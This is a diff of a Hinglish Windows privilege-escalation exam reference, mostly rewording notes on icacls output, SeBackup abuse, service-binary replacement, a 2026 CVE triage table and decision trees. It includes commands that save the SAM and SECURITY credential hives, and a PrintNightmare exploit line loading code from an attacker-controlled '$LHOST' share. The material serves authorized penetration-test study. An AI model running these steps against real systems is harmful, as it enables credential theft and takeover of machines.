 reg query "HKLM\SOFTWARE\Classes\CLSID\&lt;CLSID&gt;\InprocServer32"
 reg query "HKLM\SOFTWARE\Classes\CLSID\&lt;CLSID&gt;\LocalServer32"</code></pre><p><b>Signal:</b> woh CLSID jo privileged process activate kare, jiska HKCU override abhi na ho aur DLL path tumhare control me ho. <b>Validate karo:</b> pehle harmless test DLL register karke prove karo ki privileged process use load karta hai, original registration record karo, aur baad me apni HKCU key hata do. Privileged consumer nahi, to path nahi — sirf writable CLSID kuch prove nahi karta.</p>
 </details>
@@ -2116,34 +2116,34 @@ Kya main woh registry value modify kar sakta hun jo privileged process consume k
 Kya main DLL/config/plugin influence kar sakta hun?
 </code></pre>
 <span id="ref-13-10a-icacls-output-how-to-read-it"></span>
-<h3>icacls Output — Kaise Padhein (Ye File Kaun Replace Kar Sakta Hai?)</h3>
+<h3>icacls Output — Kaise Padho (Ye File Kaun Replace Kar Sakta Hai?)</h3>
 <p><code>[WIN:ACL] [WIN:ICACLS]</code></p>
-<p>Is app ka har <code>icacls</code> check ek hi sawaal ka jawab deta hai: <strong>kya ek low-privilege user is binary ko, iski directory ko, ya kisi aisi file ko modify/replace kar sakta hai jise ek privileged process chalata hai?</strong> Ise file par <em>aur</em> uski directory par chalao:</p>
+<p>Is app me har <code>icacls</code> check ek hi sawaal ka jawab deta hai: <strong>kya ek low-privilege user is binary ko, iski directory ko, ya kisi aisi file ko modify/replace kar sakta hai jise ek privileged process chalata hai?</strong> Ise file par <em>aur</em> uski directory par chalao:</p>
 <pre class="ref-code"><code class="language-cmd">icacls "C:\path\to\service.exe"
 icacls "C:\path\to"</code></pre>
-<p><strong>Sample output, samjhaya hua:</strong></p>
+<p><strong>Sample output, samjhaya hua hai:</strong></p>
 <pre class="ref-code"><code class="language-text">C:\path\to\service.exe NT AUTHORITY\SYSTEM:(I)(F)
                        BUILTIN\Administrators:(I)(F)
                        BUILTIN\Users:(I)(RX)
                        Everyone:(I)(M)
 
 Successfully processed 1 files; Failed processing 0 files</code></pre>
-<p><strong>Ek line ki banawat:</strong> <code>PRINCIPAL:(inheritance flags)(rights)</code> — kaun, phir permission kahan se aayi, phir woh kya kar sakta hai. Ek principal kai lines me aa sakta hai; faisla karne se pehle <strong>saari</strong> lines padho. Sample me SYSTEM aur Administrators ke paas full control hai (normal hai), <code>BUILTIN\Users</code> sirf read/run kar sakta hai, lekin <code>Everyone:(M)</code> modify kar sakta hai — wahi aakhri line privesc ka rasta hai.</p>
-<p><strong>Rights ke akshar (aakhri bracket — yahi signal hai):</strong></p>
-<table class="ref-table"><thead><tr><th>Code</th><th>Matlab</th><th>Exam verdict</th></tr></thead><tbody>
+<p><strong>Ek line aise banti hai:</strong> <code>PRINCIPAL:(inheritance flags)(rights)</code> — kaun, phir permission kahan se aayi, phir woh kya kar sakta hai. Ek principal kai lines me aa sakta hai; faisla karne se pehle <strong>saari</strong> lines padho. Sample me SYSTEM aur Administrators ke paas full control hai (normal hai), <code>BUILTIN\Users</code> sirf read/run kar sakta hai, lekin dusra group <code>Everyone:(M)</code> modify kar sakta hai — wahi aakhri line privesc ka raasta hai.</p>
+<p><strong>Rights wale akshar (aakhri bracket — yahi signal hai):</strong></p>
+<table class="ref-table"><thead><tr><th>Code</th><th>Matlab</th><th>Exam me iska matlab</th></tr></thead><tbody>
 <tr><td><code>(F)</code></td><td>Full control</td><td><strong>Replaceable</strong> — privileged process chalata hai to privesc</td></tr>
-<tr><td><code>(M)</code></td><td>Modify — read, write, execute, delete</td><td><strong>Replaceable</strong> — hamare kaam ke liye (F) jaisa hi</td></tr>
-<tr><td><code>(W)</code></td><td>Sirf write</td><td><strong>Writable</strong> — overwrite/plant ho sakta hai; validate karo</td></tr>
+<tr><td><code>(M)</code></td><td>Modify kar sakte ho — read, write, execute, delete</td><td><strong>Replaceable</strong> — hamare kaam ke liye (F) jaisa hi</td></tr>
+<tr><td><code>(W)</code></td><td>Sirf write kar sakte ho</td><td><strong>Writable</strong> — overwrite/plant ho sakta hai; validate karo</td></tr>
 <tr><td><code>(RX)</code></td><td>Read + Execute</td><td>Sirf read/run — replaceable <strong>nahi</strong></td></tr>
-<tr><td><code>(R)</code></td><td>Sirf read</td><td>Replaceable nahi</td></tr>
-<tr><td><code>(D)</code></td><td>Delete</td><td>Delete/rename karke plant ho sakta hai — validate karo</td></tr>
+<tr><td><code>(R)</code></td><td>Sirf read</td><td>Replace nahi kar sakte</td></tr>
+<tr><td><code>(D)</code></td><td>Delete</td><td>Delete/rename karke apni file rakh sakte ho — validate karo</td></tr>
 </tbody></table>
-<p>Chhote granular rights bhi dikh sakte hain: <code>(WD)</code> write data / file jodna, <code>(AD)</code> append data / subdirectory jodna, <code>(DC)</code> child delete karna, <code>(REA)</code>/<code>(WEA)</code> extended attributes read/write, <code>(X)</code> execute/traverse, <code>(S)</code> synchronize. Exam me <code>(F)</code>, <code>(M)</code> aur <code>(W)</code> hi signal hain; baaki se verdict rarely badalta hai.</p>
-<p><strong>Inheritance flags (rights se pehle wala bracket):</strong> <code>(I)</code> = parent folder se inherited; <code>(OI)</code> = object inherit, andar ki files ko milta hai; <code>(CI)</code> = container inherit, subfolders ko milta hai; <code>(IO)</code> = sirf inherit, is object par khud laagu nahi; <code>(NP)</code> = children tak aage mat badhao. <code>(I)</code> nahi hai matlab permission isi object par explicitly set hai. Inheritance batata hai permission kahan se aayi, ye nahi ki abuse ho sakta hai ya nahi — woh rights wala bracket tay karta hai.</p>
-<p><strong><code>(DENY)</code> lines:</strong> <code>BUILTIN\Users:(DENY)(W)</code> jaisi line us right ko rok deti hai, chahe dusri line allow karti ho — deny, allow ko hara deta hai. Tumhare user ya group par write/modify ka DENY hai to allow wali line rasta nahi bachayegi.</p>
-<p><strong>Kise dhoondho:</strong> apna user, <code>BUILTIN\Users</code>, <code>Everyone</code>, <code>NT AUTHORITY\Authenticated Users</code> aur <code>NT AUTHORITY\INTERACTIVE</code>. Inme se kisi ke paas service binary, uski directory, autorun binary ya scheduled-task binary par <code>(F)</code>, <code>(M)</code> ya <code>(W)</code> hai, to wahi privesc ka rasta hai: replace, overwrite ya plant karo, phir privileged process ko restart/trigger karo. Sirf <code>(RX)</code>/<code>(R)</code> matlab padh aur chala sakte ho, replace nahi — enumeration jaari rakho. SYSTEM/Administrators ke paas <code>(F)</code> hona normal hai, uska koi matlab nahi.</p>
+<p>Chhote-chhote granular rights bhi dikh sakte hain: <code>(WD)</code> write data / file jodna hai, <code>(AD)</code> append data / subdirectory jodna hai, <code>(DC)</code> child delete karna hai, <code>(REA)</code>/<code>(WEA)</code> extended attributes read/write karna hai, <code>(X)</code> execute/traverse karna hai, <code>(S)</code> synchronize karna hai. Exam me <code>(F)</code>, <code>(M)</code> aur <code>(W)</code> hi signal hain; baaki se faisla rarely hi badalta hai.</p>
+<p><strong>Inheritance wale flags (rights se pehle wala bracket):</strong> <code>(I)</code> = parent folder se inherited hai; <code>(OI)</code> = object inherit hai, andar ki files ko milta hai; <code>(CI)</code> = container inherit hai, subfolders ko milta hai; <code>(IO)</code> = sirf inherit hota hai, is object par khud laagu nahi hota; <code>(NP)</code> = children tak aage mat badhao, ye kehta hai. <code>(I)</code> nahi hai matlab permission isi object par saaf taur par set hai. Inheritance sirf batata hai ki permission kahan se aayi, ye nahi ki abuse ho sakta hai ya nahi — wo rights wala bracket tay karta hai.</p>
+<p><strong><code>(DENY)</code> lines:</strong> <code>BUILTIN\Users:(DENY)(W)</code> jaisi line us right ko rok deti hai, chahe dusri line allow karti ho — deny hamesha allow ko hara deta hai. Tumhare user ya group par write/modify ka DENY hai to allow wali line raasta nahi bachayegi.</p>
+<p><strong>Kise dhoondho:</strong> apna user, <code>BUILTIN\Users</code>, <code>Everyone</code>, <code>NT AUTHORITY\Authenticated Users</code> aur <code>NT AUTHORITY\INTERACTIVE</code>. Inmein se kisi ke paas service binary, uski directory, autorun binary ya scheduled-task binary par <code>(F)</code>, <code>(M)</code> ya <code>(W)</code> hai, to wahi privesc ka raasta hai: replace, overwrite ya plant karo, phir privileged process ko restart/trigger karo. Sirf <code>(RX)</code>/<code>(R)</code> matlab padh aur chala sakte ho, replace nahi kar sakte — enumeration karte raho. SYSTEM/Administrators ke paas <code>(F)</code> hona normal hai, usse kuch nahi hota.</p>
 <p><strong>Directory vs file:</strong> <em>directory</em> par write bhi matter karta hai, chahe file khud locked down ho — tum andar ki file delete, rename ya replace kar sakte ho, ya woh DLL/config plant kar sakte ho jo process load karta hai. Sirf aakhri nahi, har path segment check karo (unquoted-path segment checks §13.3 me hain).</p>
-<p><strong>Worked verdicts:</strong></p>
+<p><strong>Example dekar faisla:</strong></p>
 <pre class="ref-code"><code class="language-text">BUILTIN\Users:(I)(M) C:\path\to\service.exe
   VERDICT: REPLACEABLE - Users can modify the service binary. Privesc path.
 BUILTIN\Users:(I)(RX) C:\path\to\service.exe
@@ -2151,13 +2151,13 @@ BUILTIN\Users:(I)(RX) C:\path\to\service.exe
 BUILTIN\Users:(OI)(CI)(M) C:\path\to
   VERDICT: DIRECTORY is writable - plant/replace inside it even if the
   .exe itself is locked down. Check every path segment (see 13.3).</code></pre>
-<p>Sirf authorized, in-scope targets par use karo aur current exam rules follow karo. Jo binary replace karo uska backup rakho aur kaam ho jane par restore karo.</p>
+<p>Sirf authorized, in-scope targets par use karo aur current exam rules follow karo. Jo binary replace karo uska backup rakho aur kaam ho jane par use restore kar do.</p>
 <h3>Writable-location sweep</h3><pre class="ref-code"><code class="language-cmd">echo %PATH%
 icacls "C:\Program Files"
 icacls "C:\Program Files (x86)"
 icacls C:\ProgramData
 icacls "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup"
-dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"</code></pre><p>Har PATH directory aur startup folder ke liye sawaal wahi hai jo service binary ke liye hai: kya low-privilege user wahan likh sakta hai, aur kya privileged process wahan se execute karta hai? Jo bhi replace karo uska backup lo aur kaam ke baad restore karo.</p>
+dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"</code></pre><p>Har PATH directory aur startup folder ke liye sawaal wahi hai jo service binary ke liye hai: kya low-privilege user wahan likh sakta hai, aur kya privileged process wahan se execute karta hai? Jo bhi replace karo uska backup lo aur kaam ke baad use restore kar do.</p>
 </details>
 <details id="ref-13-11-sebackup-serestore-sensitive-file-access">
 <summary>🔐 13.12 SeBackup / SeRestore / Sensitive File Access</summary>
@@ -2167,7 +2167,7 @@ dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"</code></pre><
 <pre class="ref-code"><code class="language-text">SeBackupPrivilege
 SeRestorePrivilege
 </code></pre>
-<p>Investigate karo ki context in tak access deta hai ya nahi:</p>
+<p>Ye jaanch karo ki context in tak access deta hai ya nahi:</p>
 <pre class="ref-code"><code class="language-text">SAM
 SYSTEM
 SECURITY
@@ -2176,7 +2176,7 @@ shadow copies
 protected application files
 registry hives
 </code></pre>
-<p>Asli baat ek command ratne ke bajaye privilege ki semantics samajhna hai. Validation commands (13.7 se — yahan dobara diye hain kyunki 13.7 SeBackup validation ke liye is section ki taraf ishara karta hai):</p>
+<p>Asli baat ek command ratne ki jagah privilege ka asal matlab samajhna hai. Validation commands ye hain (13.7 se liye hain — yahan dobara diye hain kyunki 13.7 SeBackup validation ke liye is section ki taraf ishara karta hai):</p>
 <pre class="ref-code"><code class="language-powershell"># SeBackup — local hives save karo (NTDS.dit sirf DC par hai; yahan skip karo):
 whoami /priv | findstr SeBackup  # present hona ENABLED hona nahi hai — disabled privilege reg save ko access denied se fail karta hai
 reg save HKLM\SAM C:\Windows\Temp\SAM
@@ -2206,7 +2206,7 @@ reg save HKLM\SECURITY C:\Windows\Temp\SECURITY
 <li>[ ] Privileged service account</li>
 <li>[ ] Triggerable privileged operation</li>
 </ul>
-<p>Pipe activity ko processes se correlate karne ke liye Procmon/Process Explorer use karo. Sirf pipe ka NAAM privesc path prove nahi kar sakta — finding claim karne se pehle correlate karo:</p>
+<p>Pipe activity ko processes se mila kar dekhne ke liye Procmon/Process Explorer use karo. Sirf pipe ka NAAM privesc ka raasta confirm nahi kar sakta — finding claim karne se pehle mila kar dekho:</p>
 <pre class="ref-code"><code class="language-powershell"># Har interesting pipe ko uske owning process aur security descriptor se correlate karo:
 # Sysinternals PipeList (pipelist.exe) pipe name + instances dikhata hai; handle.exe
 # pipe ko uske owning PID se map karta hai; Process Explorer pipe ka process dikhata hai.
@@ -2235,7 +2235,7 @@ Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.Manufacturer -notmatch 
 sc query type= driver
 fltmc
 </code></pre>
-<p>Workflow:</p>
+<p>Kaam ka order:</p>
 <pre class="ref-code"><code class="language-text">OS name
   ↓
 Build number
@@ -2302,18 +2302,18 @@ python3 CVE-2021-1675.py "$DOMAIN/$AUTH_USER@$TARGET" -dc-ip "$DC_IP" "\\$LHOST\
 <h3>2026 Windows / AD CVE Reference --- Use Se Pehle Validate Karo</h3>
 <p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL (sharton ke saath)</span> Rule: CVE title me product area <strong>bilkul</strong> tumhe LOCAL vs REMOTE nahi batata. Action lene se pehle CVE Context Card bharo. <strong>CVE-2026-26128 LOCAL EoP hai (authorized low-priv attacker), remote SMB RCE nahi; sirf port 445 prerequisite nahi hai.</strong></p>
 <p><b>Sirf triage — use se pehle verify karo.</b> 47288 aur 55001 rows me is file me ab bhi koi date, CVSS ya fixed build nahi hai; baaki rows me ab CVSS + publication month hai (30 Nov 2026 ko NVD/MSRC se verified). Har OS ke liye fixed KB/build aur PoC status ko ab bhi target par MSRC/NVD confirmation chahiye.</p>
-<p><b>CVE-2026-26128 — fixed builds (10 Mar 2026 KBs):</b> jaise 10.0.26100.7979 aur 10.0.17763.8511. Target par check karo: <code>systeminfo | findstr Build; Get-HotFix</code> — agar build fixed build par ya usse upar hai, to CVE patched hai aur row band hai.</p>
+<p><b>CVE-2026-26128 — fixed builds (10 Mar 2026 KBs):</b> jaise 10.0.26100.7979 aur 10.0.17763.8511. Target par ye check karo: <code>systeminfo | findstr Build; Get-HotFix</code> — agar build fixed build par ya usse upar hai, to CVE patch ho chuka hai aur wo row band hai.</p>
 <table>
-<thead><tr><th>CVE</th><th>Area</th><th>CVSS · Date</th><th>Checklist action</th></tr></thead>
+<thead><tr><th>CVE</th><th>Area</th><th>CVSS · Date</th><th>Checklist me kya karna hai</th></tr></thead>
 <tbody>
-<tr><td>CVE-2026-26128</td><td>Windows SMB Server</td><td>7.8 · 10 Mar 2026</td><td><b>LOCAL EoP</b> (improper auth, CWE-287) — remote SMB RCE nahi; sirf port 445 prerequisite nahi hai. Build ≥ fixed verify karo (jaise Win11 24H2 10.0.26100.7979; Win10 1809 10.0.17763.8511). Publication par koi public PoC nahi tha.</td></tr>
-<tr><td>CVE-2026-62752</td><td>Windows Kerberos</td><td>7.8 · Aug 2026</td><td>LOCAL EoP, heap-based buffer overflow, authorized attacker. Apne OS ke Aug 2026 rollup se build verify karo (har OS ka alag KB — MSRC check karo; ek KB Win10/11/Server sab cover nahi kar sakta). PoC status recorded nahi — NVD check karo.</td></tr>
-<tr><td>CVE-2026-62773</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP. Apne OS ke Aug 2026 rollup se build verify karo (har OS ka alag KB — MSRC check karo); MSRC summary me mechanism nahi bataya gaya — NVD check karo. PoC status recorded nahi. (62766 se alag hai: alag CVE aur mechanism, wahi CVSS 7.0.)</td></tr>
+<tr><td>CVE-2026-26128</td><td>Windows SMB Server</td><td>7.8 · 10 Mar 2026</td><td><b>LOCAL EoP</b> (improper auth, CWE-287) — remote SMB RCE nahi; sirf port 445 prerequisite nahi hai. Verify karo ki build fixed build par ya usse upar hai (jaise Win11 24H2 10.0.26100.7979; Win10 1809 10.0.17763.8511). Publish hone ke time koi public PoC nahi tha.</td></tr>
+<tr><td>CVE-2026-62752</td><td>Windows Kerberos</td><td>7.8 · Aug 2026</td><td>LOCAL EoP, heap-based buffer overflow, authorized attacker. Apne OS ke Aug 2026 rollup se build verify karo (har OS ka alag KB hota hai — MSRC check karo; ek KB Win10/11/Server sab ko cover nahi kar sakta). PoC status record nahi hai — NVD check karo.</td></tr>
+<tr><td>CVE-2026-62773</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP. Apne OS ke Aug 2026 rollup se build verify karo (har OS ka alag KB — MSRC check karo); MSRC summary me mechanism nahi bataya gaya hai — NVD check karo. PoC status record nahi hai. (Ye 62766 se alag hai: CVE bhi alag hai aur mechanism bhi, bas CVSS wahi 7.0 hai.)</td></tr>
 <tr><td>CVE-2026-62766</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP, <b>double free</b>. Apne OS ke Aug 2026 rollup se build verify karo (har OS ka alag KB — MSRC check karo). PoC status recorded nahi — NVD check karo.</td></tr>
-<tr><td>CVE-2026-27912</td><td>Windows Kerberos</td><td>8.0 · Sep 2026</td><td>"ResetNightmare" LOCAL EoP. Sep 2026 rollup se build verify karo; fixed build — MSRC check karo.</td></tr>
-<tr><td>CVE-2026-47288</td><td>Windows Kerberos</td><td><b>UNVERIFIED</b></td><td>Adjacent-network prerequisites check karo — adjacent = target ke bagal wale network par attacker (wahi subnet/VLAN), internet-remote nahi. Koi date, CVSS ya fixed build nahi mila — MSRC/NVD check karo.</td></tr>
-<tr><td>CVE-2026-54121</td><td>AD CS</td><td>8.8 · Aug 2026</td><td>"Certighost" AD CS EoP. Certificate-service configuration check karo; AD file (04-active-directory.html) me §9.7B Certighost card dekho. Fixed build — MSRC check karo.</td></tr>
-<tr><td>CVE-2026-55001</td><td>Active Directory</td><td><b>UNVERIFIED</b></td><td>Is file me is CVE ke liye koi description, CWE, date, affected/fixed build ya check nahi hai. Use se pehle MSRC/NVD check karo; row ko working path mat maano. <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-55001" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-55001 ↗</a></td></tr>
+<tr><td>CVE-2026-27912</td><td>Windows Kerberos</td><td>8.0 · Sep 2026</td><td>"ResetNightmare" LOCAL EoP. Sep 2026 rollup se build verify karo; fixed build ke liye MSRC check karo.</td></tr>
+<tr><td>CVE-2026-47288</td><td>Windows Kerberos</td><td><b>UNVERIFIED</b></td><td>Adjacent-network wale prerequisites check karo — adjacent matlab target ke bagal wale network par attacker hai (wahi subnet/VLAN), internet se remote nahi. Koi date, CVSS ya fixed build nahi mila hai — MSRC/NVD check karo.</td></tr>
+<tr><td>CVE-2026-54121</td><td>AD CS</td><td>8.8 · Aug 2026</td><td>"Certighost" AD CS EoP. Certificate-service ki configuration check karo; AD file (04-active-directory.html) me §9.7B Certighost card dekho. Fixed build ke liye MSRC check karo.</td></tr>
+<tr><td>CVE-2026-55001</td><td>Active Directory</td><td><b>UNVERIFIED</b></td><td>Is file me is CVE ke liye koi description, CWE, date, affected/fixed build ya check nahi hai. Use karne se pehle MSRC/NVD check karo; is row ko chalta hua raasta mat maano. <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-55001" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-55001 ↗</a></td></tr>
 </tbody></table>
 <p>Primary sources:</p>
 <ul>
@@ -2321,12 +2321,12 @@ python3 CVE-2021-1675.py "$DOMAIN/$AUTH_USER@$TARGET" -dc-ip "$DC_IP" "\\$LHOST\
 <li><a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li>
 </ul>
 <blockquote>
-<p>Ise triage index ki tarah rakho. CVE title se exploitability ka andaza mat lagao.</p>
+<p>Ise triage index ki tarah rakho. CVE ke title se ye andaza mat lagao ki exploit chalega ya nahi.</p>
 </blockquote>
 </details>
 <details id="ref-13-14-windows-privesc-decision-tree">
 <summary>★ 13.15 Windows PrivEsc Decision Tree --- 60-Second Triage Pass</summary>
-<p><b>Use karo:</b> baseline ke baad vectors ko order me dekho aur woh branch park kar do jisme privileged context, control ya trigger missing ho. Har identity change ke baad tree dobara chalao.</p>
+<p><b>Use karo:</b> baseline ke baad vectors ko order me dekho aur wo branch park kar do jisme privileged context, control ya trigger missing ho. Har identity change ke baad tree dobara chalao.</p>
 <p><code>[WIN:TREE]</code></p>
 <pre class="ref-code"><code class="language-text">LOW PRIV USER
     ↓
@@ -2412,7 +2412,7 @@ sc query &lt;SERVICE&gt;
 icacls "C:\path\to\service.exe"
 icacls "C:\path\to"
 </code></pre>
-<p>Jahan available ho, wahan sirf scanner output par bharosa karne ke bajaye service-control permissions confirm karne ke liye AccessChk use karo.</p>
+<p>Jahan mile, wahan sirf scanner output par bharosa karne ki jagah service-control permissions confirm karne ke liye AccessChk use karo.</p>
 <h4>Tree C — Unquoted service path</h4>
 <pre class="ref-code"><code class="language-text">SPACES WALA UNQUOTED PATH
   ↓
@@ -2482,7 +2482,7 @@ Kya process/service/task reliably trigger ho sakta hai?
 <pre class="ref-code"><code class="language-cmd">where.exe &lt;binary&gt;
 icacls "C:\candidate\directory"
 </code></pre>
-<p>Use karne layak Procmon filters:</p>
+<p>Kaam ke Procmon filters ye hain:</p>
 <pre class="ref-code"><code class="language-text">Process Name is &lt;target&gt;
 Result is NAME NOT FOUND
 Result is PATH NOT FOUND
@@ -2527,7 +2527,7 @@ Kya privilege use karke data copy/read ho sakta hai?
 vssadmin list shadows
 reg query HKLM\SOFTWARE  # HKLM\SAM sirf SYSTEM ke roop me readable hai — reg query HKLM\SAM sirf SYSTEM shell me chalao
 </code></pre>
-<p>Ye maan lene se bacho ki <code>SeBackupPrivilege = SYSTEM</code>; pehle pakka karo ki ye current process ko kaunsa protected data padhne deta hai.</p>
+<p>Ye maan lene se bacho ki ye privilege <code>SeBackupPrivilege = SYSTEM</code>; pehle pakka karo ki ye current process ko kaunsa protected data padhne deti hai.</p>
 <h4>Tree H — <code>SeDebugPrivilege</code> / ownership-style privileges</h4>
 <pre class="ref-code"><code class="language-text">SeDebug / SeTakeOwnership / related privilege
   ↓
@@ -2557,7 +2557,7 @@ Kya mere paas required masterkey/logon context hai?
   ↓
 Recovered credential ko jahan appropriate ho in-scope services ke against test karo
 </code></pre>
-<p>Kaam ki enumeration:</p>
+<p>Kaam ki enumeration ye hai:</p>
 <pre class="ref-code"><code class="language-cmd">cmdkey /list
 dir /a "%APPDATA%\Microsoft\Credentials" 2&gt;nul
 dir /a "%LOCALAPPDATA%\Microsoft\Credentials" 2&gt;nul
@@ -2591,7 +2591,7 @@ Kya interaction privileged token/action de sakta hai?
 </code></pre>
 <pre class="ref-code"><code class="language-powershell">Get-ChildItem \\.\pipe\
 </code></pre>
-<p>Jab mumkin ho, Process Explorer/Procmon se correlate karo.</p>
+<p>Jab ho sake, Process Explorer/Procmon se mila kar dekho.</p>
 <h4>Tree L — Driver / kernel CVE: aakhri sahara</h4>
 <pre class="ref-code"><code class="language-text">WINDOWS BUILD / DRIVER MATCH
   ↓
@@ -2613,8 +2613,8 @@ driverquery /v | findstr /I "&lt;driver&gt;"  # test ho rahe driver ke liye filt
 REM Poori triage: ref-13-12-kernel-driver-cve-triage dekho (13.14) — WMIC naye Windows par
 REM deprecated/absent hai; upar wale Get-HotFix / Get-CimInstance use karo.
 </code></pre>
-<h3>Windows 10-second "peeche jaana worth hai?" test</h3>
-<p>Har candidate ke liye jawab do:</p>
+<h3>Windows ka 10-second wala "peeche jaana worth hai?" test</h3>
+<p>Har candidate ke liye in sawaalon ke jawab do:</p>
 <pre class="ref-code"><code class="language-text">1. Kaunsi privileged identity vulnerable action execute/own karti hai?
 2. Main exact kaunsa service/file/registry/task/token object control kar sakta hun?
 3. Kya main ise abhi trigger kar sakta hun ya natural trigger predict kar sakta hun?
